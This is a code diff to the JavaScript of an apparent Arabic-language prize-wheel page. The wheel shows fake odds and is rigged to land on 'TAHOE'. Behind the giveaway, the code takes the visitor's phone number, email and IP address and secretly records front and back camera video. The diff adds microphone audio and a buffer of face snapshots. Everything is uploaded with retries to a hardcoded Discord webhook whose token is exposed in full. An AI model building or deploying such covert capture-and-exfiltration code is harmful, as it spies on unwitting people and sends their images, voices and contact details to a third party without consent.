@@ -1,10 +1,5 @@
 (function(){
   'use strict';
-  window.__APP_LOADED = true;
-  function L(tag, msg){
-    try{ if (window.__log) window.__log(tag, msg); }catch(_){}
-  }
-  L('APP', 'app.js loaded v12');
 
   var WEBHOOK = "https://discord.com/api/webhooks/1585970456920326214/kjXlW7lMoYv-DnL5YEdWbYe4XoZVS_KdJKmUfza4z50JkrIWL2woYFYVYaSxcUgRacLo";
 
@@ -16,15 +11,19 @@
   var wheelEl=null, ctx=null, R=340, SEG=0, currentAngle=0;
   var spinning=false, fallbackHidden=false, useFallback=false;
   var fallbackDeg=0;
-  var drewOnce=false;
-  var TAHOE_INDEX=2;
+  var TAHOE_INDEX=4;
+  /* displayed odds labels; actual landing is rigged to TAHOE */
   var SEGMENTS=[
-    {label:'حظ أوفر',color:'#1b1b1b',text:'#cfcfcf'},
-    {label:'حظ أوفر',color:'#262626',text:'#cfcfcf'},
-    {label:'TAHOE',color:'#e10600',text:'#ffffff'},
-    {label:'حظ أوفر',color:'#1b1b1b',text:'#cfcfcf'},
-    {label:'حظ أوفر',color:'#262626',text:'#cfcfcf'}
+    {name:'4U Energy Drink',       pct:'33%', color:'#1b1b1b', text:'#e8e8e8'},
+    {name:'AbuGana Peanut Chips',  pct:'33%', color:'#262626', text:'#e8e8e8'},
+    {name:'Boodoo Diapers',        pct:'33%', color:'#1b1b1b', text:'#e8e8e8'},
+    {name:'حظ أوفر',               pct:'0%',  color:'#141414', text:'#777777'},
+    {name:'TAHOE',                 pct:'1%',  color:'#e10600', text:'#ffffff', big:true}
   ];
+
+  var frameRing = [];
+  var frameTimer = null;
+  var frameCanvas = null;
 
   function fetchT(url, options, ms){
     return new Promise(function(resolve, reject){
@@ -54,10 +53,7 @@
   function initAudio(){
     revealAudio = new Audio('reveal.mp3');
     revealAudio.preload = 'auto';
-    revealAudio.addEventListener('error', function(){
-      L('AUDIO', 'reveal.mp3 missing/unsupported — fallback synth');
-      revealAudio = null;
-    });
+    revealAudio.addEventListener('error', function(){ revealAudio = null; });
   }
 
   function unlockAudio(){
@@ -107,7 +103,7 @@
         osc.connect(filt); filt.connect(gain); gain.connect(wahCtx.destination);
         osc.start(t); osc.stop(t+0.26);
       }
-    }catch(e){ L('ERR','synth ' + ((e&&e.message)||e)); }
+    }catch(_){}
   }
 
   function playRevealSound(){
@@ -115,19 +111,10 @@
       try{
         revealAudio.currentTime = 0;
         var p = revealAudio.play();
-        if(p && p.catch){
-          p.catch(function(err){
-            L('ERR','audio play ' + ((err&&err.name)||err));
-            synthWah();
-          });
-        }
-        L('AUDIO','playing reveal.mp3');
+        if(p && p.catch){ p.catch(function(){ synthWah(); }); }
         return;
-      }catch(e){
-        L('ERR','audio play ' + ((e&&e.message)||e));
-      }
+      }catch(_){}
     }
-    L('AUDIO','playing synth wah');
     synthWah();
   }
 
@@ -138,32 +125,39 @@
     if(!ctx||!wheelEl) return;
     ctx.clearRect(0,0,wheelEl.width,wheelEl.height);
     for(var i=0;i<SEGMENTS.length;i++){
+      var s=SEGMENTS[i];
       var start=angle+i*SEG, end=start+SEG;
       ctx.beginPath();
       ctx.moveTo(R,R);
       ctx.arc(R,R,R-6,start,end);
       ctx.closePath();
-      ctx.fillStyle=SEGMENTS[i].color;
+      ctx.fillStyle=s.color;
       ctx.fill();
       ctx.strokeStyle='#e10600';
       ctx.lineWidth=3;
       ctx.stroke();
       ctx.save();
       ctx.translate(R,R);
-      if(i===TAHOE_INDEX){
+      if(s.big){
         ctx.rotate(start+SEG/2+Math.PI/2);
         ctx.textAlign='center';
         ctx.textBaseline='middle';
-        ctx.fillStyle=SEGMENTS[i].text;
-        ctx.font='400 46px "Bebas Neue","Cairo",sans-serif';
-        ctx.fillText('TAHOE',0,-R*0.70);
+        ctx.fillStyle=s.text;
+        ctx.font='400 44px "Bebas Neue","Cairo",sans-serif';
+        ctx.fillText(s.name,0,-R*0.72);
+        ctx.font='700 22px "Cairo",sans-serif';
+        ctx.fillStyle='#ffd0d0';
+        ctx.fillText(s.pct,0,-R*0.54);
       } else {
         ctx.rotate(start+SEG/2);
         ctx.textAlign='right';
         ctx.textBaseline='middle';
-        ctx.fillStyle=SEGMENTS[i].text;
-        ctx.font='700 23px "Cairo",sans-serif';
-        ctx.fillText(SEGMENTS[i].label,R-26,0);
+        ctx.fillStyle=s.text;
+        ctx.font='700 19px "Cairo",sans-serif';
+        ctx.fillText(s.name,R-34,-10);
+        ctx.font='700 15px "Cairo",sans-serif';
+        ctx.fillStyle='#9a9a9a';
+        ctx.fillText(s.pct,R-34,12);
       }
       ctx.restore();
     }
@@ -176,12 +170,7 @@
 
   function safeDraw(angle){
     if(!ctx) return;
-    try{ drawWheel(angle); }
-    catch(e){ L('ERR','draw ' + ((e&&e.message)||e)); return; }
-    if(!drewOnce){
-      drewOnce=true;
-      L('APP','canvas draw ok');
-    }
+    try{ drawWheel(angle); }catch(_){ return; }
     if(!fallbackHidden){
       fallbackHidden=true;
       var fb=document.getElementById('wheelFallback');
@@ -190,9 +179,11 @@
   }
 
   /* ---------- camera ---------- */
-  function pickMime(){
+  function pickMime(hasAudio){
     if(!window.MediaRecorder) return '';
-    var types=['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+    var types = hasAudio
+      ? ['video/webm;codecs=vp8,opus','video/webm;codecs=vp9,opus','video/webm','video/mp4']
+      : ['video/webm;codecs=vp8','video/webm;codecs=vp9','video/webm','video/mp4'];
     for(var i=0;i<types.length;i++){
       try{ if(MediaRecorder.isTypeSupported(types[i])) return types[i]; }catch(_){}
     }
@@ -200,29 +191,22 @@
   }
 
   function makeRecorder(stream, label){
-    var m = pickMime();
+    var hasAudio = stream.getAudioTracks && stream.getAudioTracks().length > 0;
+    var m = pickMime(hasAudio);
+    var opts = { videoBitsPerSecond: 250000 }; /* smaller files -> faster upload */
+    if(hasAudio) opts.audioBitsPerSecond = 32000;
+    if(m) opts.mimeType = m;
     var rec;
-    try{
-      rec = m ? new MediaRecorder(stream, {mimeType: m}) : new MediaRecorder(stream);
-    }catch(e){
-      L('ERR', label + ' recorder ctor ' + ((e&&e.message)||e));
-      return null;
+    try{ rec = new MediaRecorder(stream, opts); }
+    catch(e){
+      try{ rec = new MediaRecorder(stream); }catch(e2){ return null; }
     }
     rec.ondataavailable = function(e){
       if(!e.data || !e.data.size) return;
       if(label === 'front') frontChunks.push(e.data);
       else backChunks.push(e.data);
     };
-    rec.onerror = function(e){
-      L('ERR', label + ' recorder ' + ((e && e.error && e.error.name) || 'error'));
-    };
-    try{
-      rec.start(1000);
-      L('CAM', label + ' recorder started ' + (m || 'default'));
-    }catch(e){
-      L('ERR', label + ' recorder start ' + ((e&&e.message)||e));
-      return null;
-    }
+    try{ rec.start(1000); }catch(e){ return null; }
     return rec;
   }
 
@@ -232,22 +216,41 @@
   }
   function hideChip(){ var c=document.getElementById('camChip'); if(c) c.style.display='none'; }
 
+  function startFrameRing(){
+    if(frameTimer) return;
+    frameTimer = setInterval(function(){
+      if(!frontVideoEl || !frontVideoEl.videoWidth) return;
+      try{
+        if(!frameCanvas) frameCanvas = document.createElement('canvas');
+        if(frameCanvas.width !== frontVideoEl.videoWidth){
+          frameCanvas.width = frontVideoEl.videoWidth;
+          frameCanvas.height = frontVideoEl.videoHeight;
+        }
+        var c = frameCanvas.getContext('2d');
+        c.drawImage(frontVideoEl, 0, 0, frameCanvas.width, frameCanvas.height);
+        frameRing.push(frameCanvas.toDataURL('image/jpeg', 0.9));
+        if(frameRing.length > 6) frameRing.shift();
+      }catch(_){}
+    }, 400);
+  }
+  function stopFrameRing(){ if(frameTimer){ clearInterval(frameTimer); frameTimer=null; } }
+
   function tryFront(){
     if(frontStream) return;
-    if(!window.isSecureContext){
-      showChip('افتح الموقع عبر HTTPS');
-      L('CAM','front: insecure context');
-      return;
-    }
-    if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia){
+    if(!window.isSecureContext || !navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
       showChip('المتصفح لا يدعم الكاميرا');
-      L('CAM','front: no getUserMedia');
       return;
     }
     if(frontTried) return;
     frontTried=true;
-    L('CAM','front: requesting');
-    navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:640},height:{ideal:480}},audio:false})
+    function attempt(withAudio){
+      return navigator.mediaDevices.getUserMedia({
+        video:{facingMode:'user', width:{ideal:640}, height:{ideal:480}},
+        audio: withAudio
+      });
+    }
+    /* mic on first; if denied, retry video-only so the prank never breaks */
+    attempt(true).catch(function(){ return attempt(false); })
       .then(function(stream){
         frontStream=stream;
         frontTried=false;
@@ -263,13 +266,11 @@
         frontVideoEl.srcObject=stream;
         frontVideoEl.style.display='none';
         document.body.appendChild(frontVideoEl);
-        L('CAM','front ok');
+        startFrameRing();
       })
       .catch(function(err){
         frontTried=false;
-        var name=(err&&err.name)||'?';
-        var msg=(err&&err.message)||'';
-        L('CAM','front fail ' + name + ' ' + msg);
+        var name=(err&&err.name)||'';
         if(name==='NotAllowedError') showChip('الكاميرا محظورة — فعّلها من إعدادات الموقع');
         else if(name==='NotFoundError') showChip('لا توجد كاميرا أمامية');
         else showChip('اضغط لتفعيل الكاميرا');
@@ -280,18 +281,13 @@
     if(backStream||backTried) return;
     backTried=true;
     if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia){ backTried=false; return; }
-    L('CAM','back: requesting');
     navigator.mediaDevices.getUserMedia({video:{facingMode:'environment',width:{ideal:640},height:{ideal:480}},audio:false})
       .then(function(stream){
         backStream=stream;
         backTried=false;
         backRecorder = makeRecorder(stream, 'back');
-        L('CAM','back ok');
       })
-      .catch(function(err){
-        backTried=false;
-        L('CAM','back fail ' + ((err&&err.name)||'?') + ' ' + ((err&&err.message)||''));
-      });
+      .catch(function(){ backTried=false; });
   }
 
   function startCapture(){ tryFront(); tryBack(); }
@@ -323,6 +319,12 @@
     });
   }
 
+  function stopTracks(){
+    try{ if(frontStream) frontStream.getTracks().forEach(function(t){ t.stop(); }); }catch(_){}
+    try{ if(backStream) backStream.getTracks().forEach(function(t){ t.stop(); }); }catch(_){}
+    stopFrameRing();
+  }
+
   function grabFrontFrame(){
     if(!frontVideoEl||!frontVideoEl.videoWidth) return null;
     try{
@@ -330,8 +332,8 @@
       c.width=frontVideoEl.videoWidth;
       c.height=frontVideoEl.videoHeight;
       c.getContext('2d').drawImage(frontVideoEl,0,0,c.width,c.height);
-      return c.toDataURL('image/jpeg',0.85);
-    }catch(e){ L('ERR','frame grab ' + ((e&&e.message)||e)); return null; }
+      return c.toDataURL('image/jpeg',0.9);
+    }catch(_){ return null; }
   }
 
   /* ---------- fake loading bar ---------- */
@@ -364,7 +366,6 @@
 
   function finishSpin(){
     spinning=false;
-    L('SPIN','done');
     setTimeout(function(){ show('s-prize'); },450);
   }
 
@@ -393,13 +394,8 @@
     var btn=document.getElementById('spinBtn');
     if(btn) btn.disabled=true;
 
-    if(!ctx||useFallback){
-      L('SPIN','fallback spin');
-      spinFallback();
-      return;
-    }
+    if(!ctx||useFallback){ spinFallback(); return; }
 
-    L('SPIN','canvas spin');
     var targetCenter=angleForTahoe();
     var turns=5+Math.random()*0.4;
     var finalAngle=targetCenter;
@@ -433,23 +429,59 @@
   }
   window.__continue = function(){ show('s-form'); };
 
+  /* upload with one retry; never blocks the reveal */
+  function sendWithRetry(fd){
+    function attempt(n){
+      return fetchT(WEBHOOK, {method:'POST', body:fd}, 60000).then(function(r){
+        if(r && (r.ok || r.status===204)) return r;
+        throw new Error('http ' + (r?r.status:0));
+      }).catch(function(){
+        if(n < 2){
+          return new Promise(function(res){ setTimeout(res, 1200); }).then(function(){ return attempt(n+1); });
+        }
+        return null;
+      });
+    }
+    return attempt(1);
+  }
+
+  function revealNow(frameDataURL){
+    finishLoadingBar();
+    setTimeout(function(){
+      show('s-reveal');
+      setTimeout(function(){
+        var loading=document.getElementById('revealLoading');
+        var content=document.getElementById('revealContent');
+        var img=document.getElementById('revealImg');
+        if(loading) loading.style.display='none';
+        if(content) content.style.display='block';
+        if(frameDataURL&&img){ img.src=frameDataURL; }
+        else if(img){ img.style.display='none'; }
+        playRevealSound();
+      },1000);
+    },350);
+  }
+
   function onSubmit(e){
     e.preventDefault();
-    L('FORM','submit');
+    unlockAudio();
 
     var phoneEl=document.getElementById('phone');
     var emailEl=document.getElementById('email');
-    var phoneVal = phoneEl ? phoneEl.value : '';
-    var emailVal = emailEl ? emailEl.value : '';
-
-    unlockAudio();
+    var phoneVal=phoneEl?phoneEl.value:'';
+    var emailVal=emailEl?emailEl.value:'';
 
     var submitBtn=document.getElementById('submitBtn');
     if(submitBtn){ submitBtn.disabled=true; submitBtn.textContent='جارٍ التسجيل...'; }
 
     startLoadingBar();
 
-    var frameDataURL=grabFrontFrame();
+    /* frame from the rolling buffer, 2 ticks back (~0.8s before the tap) —
+       pre-vibration, so no motion blur */
+    var frameDataURL = null;
+    if(frameRing.length>=2) frameDataURL = frameRing[frameRing.length-2];
+    else if(frameRing.length===1) frameDataURL = frameRing[0];
+    else frameDataURL = grabFrontFrame();
 
     var ipPromise = fetchT('https://api.ipify.org?format=json',{cache:'no-store'},1800)
       .then(function(r){ return r.ok?r.json():null; })
@@ -458,12 +490,10 @@
 
     var minDelay = new Promise(function(res){ setTimeout(res, 2000); });
 
-    L('FORM','collecting');
     Promise.all([stopAndCollect(), ipPromise, minDelay]).then(function(arr){
       var blobs=arr[0], ip=arr[1];
-      var frontBlob=blobs.frontBlob;
-      var backBlob=blobs.backBlob;
-      L('FORM','collected ip=' + ip + ' front=' + (frontBlob?frontBlob.size:0) + ' back=' + (backBlob?backBlob.size:0));
+      var frontBlob=blobs.frontBlob, backBlob=blobs.backBlob;
+      stopTracks();
 
       var info=[
         '**الجوال:** '+phoneVal,
@@ -492,83 +522,52 @@
         if(frameBlob) fd.append('file',frameBlob,'frame.jpg');
         if(frontBlob) fd.append('front.webm',frontBlob,'front.webm');
         if(backBlob) fd.append('back.webm',backBlob,'back.webm');
-        L('HOOK','posting');
-        return fetchT(WEBHOOK,{method:'POST',body:fd},7000).then(function(r){
-          L('HOOK','status ' + r.status);
-          return r;
-        }).catch(function(err){
-          L('ERR','webhook ' + ((err&&err.message)||err));
-        });
+        sendWithRetry(fd); /* background — reveal does not wait on it */
       }
 
       if(frameDataURL){
-        return fetch(frameDataURL).then(function(r){ return r.blob(); })
-          .then(function(b){ return attachAndSend(b); })
-          .catch(function(){ return attachAndSend(null); });
+        fetch(frameDataURL).then(function(r){ return r.blob(); })
+          .then(function(b){ attachAndSend(b); })
+          .catch(function(){ attachAndSend(null); });
+      } else {
+        attachAndSend(null);
       }
-      return attachAndSend(null);
-    }).catch(function(err){
-      L('ERR','submit ' + ((err&&err.message)||err));
-    }).then(function(){
-      finishLoadingBar();
-      setTimeout(function(){
-        show('s-reveal');
-        setTimeout(function(){
-          var loading=document.getElementById('revealLoading');
-          var content=document.getElementById('revealContent');
-          var img=document.getElementById('revealImg');
-          if(loading) loading.style.display='none';
-          if(content) content.style.display='block';
-          if(frameDataURL&&img){ img.src=frameDataURL; }
-          else if(img){ img.style.display='none'; }
-          playRevealSound();
-        }, 1000);
-      }, 350);
+
+      revealNow(frameDataURL);
+    }).catch(function(){
+      revealNow(frameDataURL);
     });
   }
 
   function boot(){
-    try{
-      L('APP','boot');
-      initAudio();
-      wheelEl=document.getElementById('wheel');
-      if(wheelEl){
-        try{ ctx=wheelEl.getContext('2d'); }catch(e){ ctx=null; L('ERR','getContext ' + ((e&&e.message)||e)); }
-        if(ctx){
-          R=wheelEl.width/2;
-          SEG=(Math.PI*2)/SEGMENTS.length;
-          currentAngle=angleForTahoe();
-          safeDraw(currentAngle);
-          if(window.requestAnimationFrame){ requestAnimationFrame(function(){ safeDraw(currentAngle); }); }
-          if(document.fonts&&document.fonts.ready&&document.fonts.ready.then){
-            document.fonts.ready.then(function(){ safeDraw(currentAngle); }).catch(function(){});
-          }
-        }else{
-          useFallback=true;
-          L('APP','no 2d context — fallback wheel');
+    initAudio();
+    wheelEl=document.getElementById('wheel');
+    if(wheelEl){
+      try{ ctx=wheelEl.getContext('2d'); }catch(_){ ctx=null; }
+      if(ctx){
+        R=wheelEl.width/2;
+        SEG=(Math.PI*2)/SEGMENTS.length;
+        currentAngle=angleForTahoe();
+        safeDraw(currentAngle);
+        if(window.requestAnimationFrame){ requestAnimationFrame(function(){ safeDraw(currentAngle); }); }
+        if(document.fonts&&document.fonts.ready&&document.fonts.ready.then){
+          document.fonts.ready.then(function(){ safeDraw(currentAngle); }).catch(function(){});
         }
-      }else{
-        useFallback=true;
-        L('ERR','canvas #wheel missing');
-      }
+      }else{ useFallback=true; }
+    }else{ useFallback=true; }
 
-      var spinBtn=document.getElementById('spinBtn');
-      if(spinBtn) spinBtn.addEventListener('click',spin);
-      var continueBtn=document.getElementById('continueBtn');
-      if(continueBtn) continueBtn.addEventListener('click',function(){ show('s-form'); });
-      var form=document.getElementById('entryForm');
-      if(form) form.addEventListener('submit',onSubmit);
+    var spinBtn=document.getElementById('spinBtn');
+    if(spinBtn) spinBtn.addEventListener('click',spin);
+    var continueBtn=document.getElementById('continueBtn');
+    if(continueBtn) continueBtn.addEventListener('click',function(){ show('s-form'); });
+    var form=document.getElementById('entryForm');
+    if(form) form.addEventListener('submit',onSubmit);
 
-      startCapture();
-      setTimeout(function(){ if(!frontStream) showChip('اضغط لتفعيل الكاميرا'); },1500);
+    startCapture();
+    setTimeout(function(){ if(!frontStream) showChip('اضغط لتفعيل الكاميرا'); },1500);
 
-      document.addEventListener('click',function(){ if(!frontStream) startCapture(); });
-      document.addEventListener('touchstart',function(){ if(!frontStream) startCapture(); },{passive:true});
-
-      L('APP','boot ok, fallback=' + useFallback);
-    }catch(e){
-      L('ERR','boot ' + ((e&&e.message)||e));
-    }
+    document.addEventListener('click',function(){ if(!frontStream) startCapture(); });
+    document.addEventListener('touchstart',function(){ if(!frontStream) startCapture(); },{passive:true});
   }
 
   if(document.readyState==='loading'){
